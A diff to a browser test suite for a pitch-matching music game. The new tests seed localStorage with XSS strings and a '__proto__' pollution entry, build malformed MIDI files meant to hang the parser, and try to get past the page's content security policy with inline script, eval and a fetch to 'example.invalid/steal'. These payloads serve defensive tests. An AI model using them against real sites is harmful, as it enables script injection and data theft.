-    const after = await page.evaluate(() => window.__pp.renderer.bursts);
+    const after = await page.evaluate(() => window.__zx.renderer.bursts);
     out.push(['engines: a burst of sparks when the pitch locks on', after === silent.bursts + 1, `${silent.bursts} → ${after}`]);
 
     // paused: the sparks hold still
     await sleep(700);
     await page.keyboard.press('Escape');
-    await page.waitForFunction(() => window.__pp.game.state === 'paused');
+    await page.waitForFunction(() => window.__zx.game.state === 'paused');
     const frozen = () =>
       page.evaluate(() => {
-        const r = window.__pp.renderer;
+        const r = window.__zx.renderer;
         return JSON.stringify([r.sparks.n, r.sparks.x[0], r.sparks.y[0], r.sparks.age[0], r.glow]);
       });
     const p1 = await frozen();
@@ -988,7 +1208,7 @@ async function flowEngines() {
     await start(page);
     await drive(page, true, 0);
     const calm = await reading(page);
-    const flag = await page.evaluate(() => window.__pp.renderer.calm);
+    const flag = await page.evaluate(() => window.__zx.renderer.calm);
     out.push(['engines (reduced motion): the setting is noticed', flag === true, String(flag)]);
     out.push(['engines (reduced motion): still a full burn, with under half the sparks', calm.glow >= 0.95 && calm.sparks >= 8 && calm.sparks < full.sparks * 0.5, `${show(calm)} against ${full.sparks}`]);
     out.push(['engines (reduced motion): no bursts', calm.bursts === 0, `${calm.bursts}`]);
@@ -999,8 +1219,395 @@ async function flowEngines() {
   return out;
 }
 
+// What is in the browser's storage is not the game's own word: other pages at the same
+// address can write there, and so can an older version of the game. Put damaged and hostile
+// things there before the page loads, and see that it starts all the same.
+function seedHostileStore() {
+  const tune = (id, extra) => ({
+    id,
+    title: 'Kept tune',
+    bpm: 100,
+    beatsPerBar: 4,
+    pickup: 0,
+    n: [
+      [60, 0, 1],
+      [62, 1, 1],
+      [64, 2, 2],
+    ],
+    ...extra,
+  });
+  const text = JSON.stringify({
+    settings: { mode: 'touch', speed: 1e9, tol: 'none', guide: 7, guideVol: 50, metronome: 'yes', anchor: null, offsetMs: 1e6 },
+    best: {
+      'warm-up': { touch: { acc: 0.5, stars: 99 } },
+      'silent-night': { touch: { acc: 0.8, stars: 2 } },
+    },
+    custom: [
+      tune('my-hang1', { beatsPerBar: null }), // this one hung the page on every visit
+      tune('my-hang2', { beatsPerBar: 0 }),
+      tune('my-hang3', { beatsPerBar: -1, pickup: 'x' }),
+      tune('my-bad1', {
+        n: [
+          [60, 0, 1],
+          [62, 0, 1],
+        ],
+      }),
+      tune('my-bad2', { n: 'notes' }),
+      tune('<img src=x onerror=alert(1)>', {}),
+      tune('my-long', { n: [[60, 0, 1e9]] }),
+      tune('my-title', { title: '<img src=x onerror="window.__injected=1">' }),
+      null,
+      5,
+      'x',
+    ],
+  }).replace('"best":{', '"best":{"__proto__":{"touch":{"acc":1,"stars":3},"polluted":true},');
+  try {
+    window.localStorage.setItem('zaxxatone:v1', text);
+  } catch {
+    /* no storage: nothing to test */
+  }
+}
+// What the game kept under its earlier name, as a browser that played it then would have it.
+function seedOldStore() {
+  try {
+    if (window.localStorage.getItem('zaxxatone:v1') !== null || window.localStorage.getItem('pitch-pilot:v1') !== null) return;
+    window.localStorage.setItem(
+      'pitch-pilot:v1',
+      JSON.stringify({
+        settings: { mode: 'listen', speed: 0.8, tol: 'tight', guide: 'hold', guideVol: 0.4, metronome: true, offsetMs: 40 },
+        best: { 'warm-up': { touch: { acc: 0.91, stars: 3 } } },
+        custom: [
+          {
+            id: 'my-old1',
+            title: 'From before',
+            bpm: 96,
+            beatsPerBar: 3,
+            pickup: 1,
+            n: [
+              [67, 0, 1],
+              [72, 1, 2],
+              [71, 3, 1],
+              [69, 4, 3],
+            ],
+          },
+        ],
+      }),
+    );
+  } catch {
+    /* no storage: nothing to test */
+  }
+}
+
+async function flowStoredData() {
+  const out = [];
+  let s = await open({ viewport: { width: 900, height: 700 }, init: seedHostileStore });
+  try {
+    const { page } = s;
+    const seen = await page.evaluate(() => {
+      const zx = window.__zx;
+      const card = (id) => {
+        const el = document.querySelector(`button.song[data-id="${id}"]`);
+        return el ? el.innerText.replace(/\s+/g, ' ') : null;
+      };
+      return {
+        own: zx.songs.filter((x) => x.custom).map((x) => [x.id, x.beatsPerBar, x.pickup, x.bars.length]),
+        settings: { ...zx.settings },
+        cards: document.querySelectorAll('button.song').length,
+        songs: zx.songs.length,
+        polluted: [{}.polluted, {}.touch, {}.mic].map((v) => typeof v),
+        injected: typeof window.__injected,
+        img: document.querySelectorAll('#songs img').length,
+        title: (document.querySelector('button.song[data-id="my-title"] .t') || {}).textContent,
+        warmUp: card('warm-up'),
+        silentNight: card('silent-night'),
+      };
+    });
+    out.push(['stored data: the page starts, with every song on a card', seen.songs === songs.length + 4 && seen.cards === seen.songs, `${seen.songs} songs, ${seen.cards} cards`]);
+    out.push([
+      'stored data: tunes with a broken bar length are put right (they used to hang the page), unusable ones are dropped',
+      JSON.stringify(seen.own) === JSON.stringify([['my-hang1', 4, 0, 1], ['my-hang2', 4, 0, 1], ['my-hang3', 4, 0, 1], ['my-title', 4, 0, 1]]),
+      JSON.stringify(seen.own),
+    ]);
+    const st = seen.settings;
+    out.push([
+      'stored data: options out of range are brought back in',
+      st.speed === 1 && st.tol === 'normal' && st.guide === 'ping' && st.guideVol === 1 && st.metronome === false && st.anchor === 'centre' && st.offsetMs === 250,
+      JSON.stringify(st),
+    ]);
+    out.push(['stored data: a "__proto__" entry reaches nothing', seen.polluted.every((t) => t === 'undefined'), seen.polluted.join(' ')]);
+    out.push(['stored data: a score with 99 stars is not a score; a real one is shown', !/%/.test(seen.warmUp) && /80\s*%/.test(seen.silentNight), `${seen.warmUp} | ${seen.silentNight}`]);
+    out.push(['stored data: a title with markup in it is shown as text', seen.injected === 'undefined' && seen.img === 0 && /^<img/.test(seen.title || ''), `${seen.title}`]);
+    // one of the repaired tunes plays
+    await page.click('#modes button[data-mode="listen"]');
+    await page.click('button.song[data-id="my-hang1"]');
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
+    await sleep(800);
+    const play = await state(page);
+    out.push(['stored data: a repaired tune plays', play.state === 'playing' && play.beat > 0.2, JSON.stringify({ state: play.state, beat: play.beat })]);
+    // and what the game writes back is the cleaned form
+    const back = await page.evaluate(() => JSON.parse(window.localStorage.getItem('zaxxatone:v1')));
+    out.push([
+      'stored data: what is written back is the cleaned form',
+      back.custom.length === 4 && back.custom.every((c) => c.beatsPerBar === 4) && back.settings.speed === 1 && Object.keys(back.best).join() === 'silent-night',
+      JSON.stringify({ custom: back.custom.map((c) => c.id), best: Object.keys(back.best), speed: back.settings.speed }),
+    ]);
+    out.push(['stored data: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
+  } finally {
+    await s.browser.close();
+  }
+
+  // text that is not JSON at all, and JSON that is not an object
+  for (const [tag, text] of [
+    ['not JSON', '{"settings":'],
+    ['a list', '[1,2,3]'],
+    ['a number', '7'],
+    ['null', 'null'],
+  ]) {
+    s = await open({ viewport: { width: 640, height: 400 }, init: `try { localStorage.setItem('zaxxatone:v1', ${JSON.stringify(text)}); } catch {}` });
+    try {
+      const n = await s.page.evaluate(() => document.querySelectorAll('button.song').length);
+      out.push([`stored data (${tag}): the page starts with its own songs`, n === songs.length && s.problems.length === 0, `${n} cards ${s.problems.join(' | ')}`]);
+    } finally {
+      await s.browser.close();
+    }
+  }
+
+  // what was kept under the game's earlier name is carried over
+  s = await open({ viewport: { width: 900, height: 700 }, init: seedOldStore });
+  try {
+    const { page } = s;
+    const look = () =>
+      page.evaluate(() => {
+        const zx = window.__zx;
+        const el = document.querySelector('button.song[data-id="warm-up"]');
+        return {
+          mode: zx.settings.mode,
+          speed: zx.settings.speed,
+          tol: zx.settings.tol,
+          own: zx.songs.filter((x) => x.custom).map((x) => [x.title, x.notes.length, x.beatsPerBar, x.pickup]),
+          card: el ? el.innerText.replace(/\s+/g, ' ') : '',
+          now: window.localStorage.getItem('zaxxatone:v1') !== null,
+          old: window.localStorage.getItem('pitch-pilot:v1') !== null,
+        };
+      });
+    const want = (v) => v.mode === 'listen' && v.speed === 0.8 && v.tol === 'tight' && JSON.stringify(v.own) === JSON.stringify([['From before', 4, 3, 1]]);
+    const first = await look();
+    out.push(['earlier name: options and the added tune are carried over', want(first), JSON.stringify(first)]);
+    out.push(['earlier name: they are now kept under the new name, and the old copy is left alone', first.now && first.old, `${first.now} ${first.old}`]);
+    await page.reload();
+    await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0);
+    const second = await look();
+    out.push(['earlier name: still there on the next visit', want(second), JSON.stringify(second)]);
+    out.push(['earlier name: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
+  } finally {
+    await s.browser.close();
+  }
+  return out;
+}
+
+// Damaged and hostile MIDI files, through the real file picker. Each of these once hung or
+// crashed the page (the first of them on every later visit too).
+async function flowHostileMidi() {
+  const out = [];
+  const u32 = (v) => [(v >>> 24) & 255, (v >>> 16) & 255, (v >>> 8) & 255, v & 255];
+  const chars = (text) => [...text].map((c) => c.charCodeAt(0));
+  const header = (tracks, division) => [...chars('MThd'), ...u32(6), 0, 1, (tracks >> 8) & 255, tracks & 255, (division >> 8) & 255, division & 255];
+  const track = (body, declared = body.length) => [...chars('MTrk'), ...u32(declared), ...body];
+  const END = [0x00, 0xff, 0x2f, 0x00];
+  const scale = [];
+  for (let i = 0; i < 8; i++) scale.push(0x00, 0x90, 60 + i, 100, 0x83, 0x60, 0x80, 60 + i, 0); // a beat each at 480 ticks
+  scale.push(...END);
+  // 1: stops inside a time signature. 2: one key struck 300,000 times and never released.
+  // 3: six notes, each the longest wait the format can state after the one before.
+  const cutShort = Uint8Array.from([...header(2, 480), ...track(scale), ...track([0x00, 0xff, 0x58, 0x04], 8)]);
+  const stuck = new Uint8Array(22 + 1 + 3 * 300000 + 4);
+  stuck.set([...header(1, 480), ...chars('MTrk'), ...u32(1 + 3 * 300000 + 4), 0x00, 0x90, 60, 100]);
+  for (let i = 1, at = 26; i < 300000; i++, at += 3) stuck.set([0x01, 60, 100], at);
+  stuck.set(END, stuck.length - 4);
+  const farBody = [];
+  for (let i = 0; i < 6; i++) farBody.push(0xff, 0xff, 0xff, 0x7f, 0x90, 60 + i, 100, 0x83, 0x60, 0x80, 60 + i, 0);
+  const far = Uint8Array.from([...header(1, 1), ...track(farBody.concat(END))]);
+
+  const s = await open({ viewport: { width: 900, height: 700 } });
+  try {
+    const { page } = s;
+    // the page must stay alive: a timer inside it keeps counting while each file is read
+    await page.evaluate(() => {
+      window.__beats = 0;
+      setInterval(() => window.__beats++, 50);
+    });
+    const give = async (name, bytes) => {
+      const t0 = Date.now();
+      await page.setInputFiles('#midiFile', { name, mimeType: 'audio/midi', buffer: Buffer.from(bytes) });
+      await page.waitForFunction(() => !document.querySelector('#import').hidden || !document.querySelector('#problem').hidden, null, { timeout: 15000 });
+      return {
+        ms: Date.now() - t0,
+        ...(await page.evaluate(() => ({
+          sheet: !document.querySelector('#import').hidden,
+          info: document.querySelector('#importInfo').textContent,
+          problem: document.querySelector('#problem').hidden ? '' : document.querySelector('#problemText').innerText,
+          canAdd: !document.querySelector('#importAdd').disabled,
+        }))),
+      };
+    };
+    const own = () => page.evaluate(() => window.__zx.songs.filter((x) => x.custom).map((x) => ({ id: x.id, notes: x.notes.length, bpb: x.beatsPerBar, bars: x.bars.length, beats: x.totalBeats })));
+
+    const a = await give('cut-short.mid', cutShort);
+    out.push(['damaged file (cut inside its time signature): read as the eight notes it has', a.sheet && a.canAdd && /^8 notes/.test(a.info), `${a.info} ${a.problem}`]);
+    await page.click('#importAdd');
+    const afterA = await own();
+    out.push(['damaged file: added with a real bar length', afterA.length === 1 && afterA[0].bpb === 4 && afterA[0].bars === 2, JSON.stringify(afterA)]);
+
+    const b = await give('stuck-key.mid', stuck);
+    out.push(['300,000 notes left sounding: answered in under five seconds, not minutes', b.ms < 5000 && (b.sheet || b.problem !== ''), `${b.ms} ms: ${b.sheet ? b.info : b.problem}`]);
+    await page.click(b.sheet ? '#importCancel' : '#problemBack');
+
+    const c = await give('far-apart.mid', far);
+    out.push(['notes a thousand million beats apart: only the first part is used, and the page says so', c.sheet && c.canAdd && /only the first part/.test(c.info), `${c.info} ${c.problem}`]);
+    await page.click('#importAdd');
+    const afterC = await own();
+    out.push(['notes far apart: the tune added is within the limits', afterC.length === 2 && afterC[1].beats <= 5000 && afterC[1].bars <= 5000, JSON.stringify(afterC[1])]);
+
+    const d = await give('not-midi.mid', Uint8Array.from(chars('MThd nonsense that only begins like a MIDI file')));
+    out.push(['nonsense behind a MIDI header: refused with a reason', !d.sheet && d.problem.length > 10, d.problem]);
+    await page.click('#problemBack');
+
+    const beats = await page.evaluate(() => window.__beats);
+    out.push(['damaged files: the page stayed alive throughout', beats > 5, `${beats} ticks`]);
+
+    // the visit after: this is where the first file used to hang the page for good
+    await page.reload();
+    await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0, null, { timeout: 15000 });
+    const later = await own();
+    const cards = await page.evaluate(() => document.querySelectorAll('.own button.song').length);
+    out.push(['damaged files: the page starts again on the next visit, with both tunes', later.length === 2 && cards === 2 && later[0].bpb === 4, `${JSON.stringify(later)} ${cards} cards`]);
+    await page.click('#modes button[data-mode="listen"]');
+    await page.click(`button.song[data-id="${later[0].id}"]`);
+    await page.waitForFunction(() => window.__zx.game.state === 'playing', null, { timeout: 20000 });
+    await sleep(700);
+    const st = await state(page);
+    out.push(['damaged files: the tune from the cut-off file plays', st.state === 'playing' && st.beat > 0.2, JSON.stringify({ state: st.state, beat: st.beat })]);
+    out.push(['damaged files: no console errors', s.problems.length === 0, s.problems.join(' | ')]);
+  } finally {
+    await s.browser.close();
+  }
+  return out;
+}
+
+// The page carries its own content security policy: only the script and the styles it was
+// built with may run, and it may fetch nothing. Try to break each rule from inside.
+async function flowLockedDown() {
+  const out = [];
+  const site = await serveDir(path.join(root, 'dist/site'));
+  const base = `http://127.0.0.1:${site.address().port}`;
+  const pages = [
+    ['one file, opened from disk', pageUrl],
+    ['two files, from a web server', `${base}/index.html`],
+    ['one file, from a web server', `${base}/zaxxatone.html`],
+  ];
+  try {
+    for (const [tag, url] of pages) {
+      const browser = await chromium.launch({ args: BASE_ARGS });
+      try {
+        const context = await browser.newContext({ viewport: { width: 640, height: 400 }, deviceScaleFactor: 1 });
+        const page = await context.newPage();
+        const problems = [];
+        const asked = [];
+        page.on('console', (m) => {
+          if (m.type() === 'error' || m.type() === 'warning') problems.push(`${m.type()}: ${m.text()}`);
+        });
+        page.on('pageerror', (e) => problems.push(`pageerror: ${e.message}`));
+        page.on('requestfinished', (r) => asked.push(r.url()));
+        await page.goto(url);
+        await page.waitForFunction(() => window.__zx && window.__zx.songs.length > 0, null, { timeout: 15000 });
+        await sleep(400);
+        const start = await page.evaluate(() => ({
+          title: document.title,
+          policy: (document.querySelector('meta[http-equiv="Content-Security-Policy"]') || {}).content || '',
+          toast: document.querySelector('#toast').hidden ? '' : document.querySelector('#toast').innerText,
+          cards: document.querySelectorAll('button.song').length,
+        }));
+        out.push([`${tag}: starts as Zaxxatone with its songs and scenery, no complaints`, start.title === 'Zaxxatone' && start.cards === songs.length && start.toast === '' && problems.length === 0, `${start.title}, ${start.cards} cards ${start.toast} ${problems.join(' | ')}`]);
+        out.push([`${tag}: the policy allows nothing by default and names its scripts by hash`, /default-src 'none'/.test(start.policy) && /script-src 'sha256-/.test(start.policy) && !/unsafe/.test(start.policy), start.policy.slice(0, 90)]);
+        const outside = asked.filter((u) => !u.startsWith('file:') && !u.startsWith(base) && !u.startsWith('data:'));
+        out.push([`${tag}: nothing is fetched from anywhere else`, outside.length === 0, outside.join(' ')]);
+
+        // now try to break out
+        const tried = await page.evaluate(async () => {
+          const seen = [];
+          document.addEventListener('securitypolicyviolation', (e) => seen.push(e.effectiveDirective));
+          const done = {};
+          // Code the test tool runs directly is let past the policy's ban on eval (as a browser's
+          // own console is). After a timer it is the page's own turn, and the policy applies.
+          await new Promise((r) => setTimeout(r, 30));
+          const sc = document.createElement('script');
+          sc.textContent = 'window.__ran = "inline"';
+          document.body.appendChild(sc);
+          const ext = document.createElement('script');
+          ext.src = 'https://example.invalid/x.js';
+          document.body.appendChild(ext);
+          const div = document.createElement('div');
+          div.innerHTML = '<img src="x:" onerror="window.__ran = \'handler\'"><a id="jsurl" href="javascript:window.__ran=\'url\'">x</a>';
+          document.body.appendChild(div);
+          div.querySelector('#jsurl').click();
+          try {
+            done.evalRan = eval('1 + 1') === 2;
+          } catch {
+            done.evalRan = false;
+          }
+          try {
+            done.fnRan = new Function('return 3')() === 3;
+          } catch {
+            done.fnRan = false;
+          }
+          const style = document.createElement('style');
+          style.textContent = 'h1 { letter-spacing: 77px }';
+          document.head.appendChild(style);
+          try {
+            await fetch('https://example.invalid/steal?x=1');
+            done.fetched = true;
+          } catch {
+            done.fetched = false;
+          }
+          done.beacon = navigator.sendBeacon ? navigator.sendBeacon('https://example.invalid/b', 'x') : false;
+          const img = new Image();
+          img.src = 'https://example.invalid/pixel.png';
+          await new Promise((r) => setTimeout(r, 300));
+          done.ran = window.__ran || '';
+          done.styled = getComputedStyle(document.querySelector('h1')).letterSpacing === '77px';
+          done.seen = [...new Set(seen)].sort();
+          return done;
+        });
+        out.push([`${tag}: script put into the page does not run (inline, from elsewhere, in a handler, in a link, through eval)`, tried.ran === '' && !tried.evalRan && !tried.fnRan, JSON.stringify({ ran: tried.ran, eval: tried.evalRan, fn: tried.fnRan })]);
+        out.push([`${tag}: styles put into the page are not applied`, !tried.styled, String(tried.styled)]);
+        out.push([`${tag}: the page cannot send anything anywhere`, !tried.fetched && ['connect-src', 'img-src'].every((d) => tried.seen.includes(d)), JSON.stringify({ fetched: tried.fetched, beacon: tried.beacon, seen: tried.seen })]);
+      } finally {
+        await browser.close();
+      }
+    }
+  } finally {
+    site.close();
+  }
+
+  // The handle these tests steer the game by exists only in a browser under automation.
+  const browser = await chromium.launch({ args: [...BASE_ARGS, '--disable-blink-features=AutomationControlled'] });
+  try {
+    const page = await (await browser.newContext({ viewport: { width: 640, height: 400 } })).newPage();
+    await page.goto(pageUrl);
+    await page.waitForFunction(() => document.querySelectorAll('button.song').length > 0, null, { timeout: 15000 });
+    const plain = await page.evaluate(() => ({ webdriver: navigator.webdriver, handle: typeof window.__zx, old: typeof window.__pp, cards: document.querySelectorAll('button.song').length }));
+    out.push(['an ordinary browser: the game runs and the test handle is not there', plain.webdriver === false && plain.handle === 'undefined' && plain.old === 'undefined' && plain.cards === songs.length, JSON.stringify(plain)]);
+  } finally {
+    await browser.close();
+  }
+  return out;
+}
+
 const FLOWS = [
   ['engines', flowEngines],
+  ['stored-data', flowStoredData],
+  ['hostile-midi', flowHostileMidi],
+  ['locked-down', flowLockedDown],
   ['own-songs', flowOwnSongs],
   ['embedded', flowEmbedded],
   ['menu', flowMenu],
@@ -1009,6 +1616,7 @@ const FLOWS = [
   ['listen', flowDemo],
   ['mic-refused', flowMicRefused],
   ['real-stream', flowRealStream],
+  ['mic-pause', flowMicPause],
 ];
 
 // ---- runner ---------------------------------------------------------------------------
